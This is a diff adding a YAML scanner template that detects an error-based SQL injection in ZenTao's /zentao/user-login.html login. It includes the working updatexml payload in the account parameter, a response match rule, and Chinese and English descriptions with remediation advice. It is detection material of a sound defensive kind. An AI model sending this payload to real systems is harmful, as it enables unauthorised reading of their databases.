@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-zentao-updatexml
+CVEId: "CNVD-2022-42853"
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /zentao/user-login.html
+    Headers: "Content-Type: application/x-www-form-urlencoded\nReferer: /zentao/user-login.html"
+    PostData: "account=admin'+and++updatexml(1,concat(0x1,md5(999999999)),1)+and+'1'='1"
+    AdditionalParams: ''
+    Remark: '登录接口 account 参数注入 updatexml 报错回显 md5(999999999)'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: c8c605999f3d8352d7bb792cf3fdb25
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: 'CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H'
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 禅道项目管理系统 user-login SQL注入（updatexml 报错回显）
+    Description: |
+      禅道 /zentao/user-login.html 登录接口的 account 参数未做过滤即拼入 SQL，攻击者通过 updatexml 报错注入可回显数据库任意查询结果。
+      判定依据：注入 md5(999999999)，响应体出现其固定摘要 c8c605999f3d8352d7bb792cf3fdb25 即证明注入生效（非仅凭状态码）。
+      已知边界：面向 /zentao/ 子路径部署的版本；启用统一错误处理或 WAF 拦截报错回显时漏报。
+    Solution: |
+      升级禅道到官方修复版本；对 account 参数做白名单/参数化处理；数据库账号最小权限。
+    AffectedProducts: 禅道项目管理系统（ZenTao）
+  en:
+    Name: ZenTao user-login SQL Injection (updatexml error echo)
+    Description: |
+      The account parameter of /zentao/user-login.html is concatenated into SQL without filtering; updatexml error-based injection reveals arbitrary query results.
+      Detection: inject md5(999999999); the fixed digest c8c605999f3d8352d7bb792cf3fdb25 in the response body proves injection (not status-code-only).
+      Limits: deployments under /zentao/; missed when unified error handling or WAF suppresses error echo.
+    Solution: |
+      Upgrade ZenTao; parameterize the account input; least-privilege DB accounts.
+    AffectedProducts: ZenTao
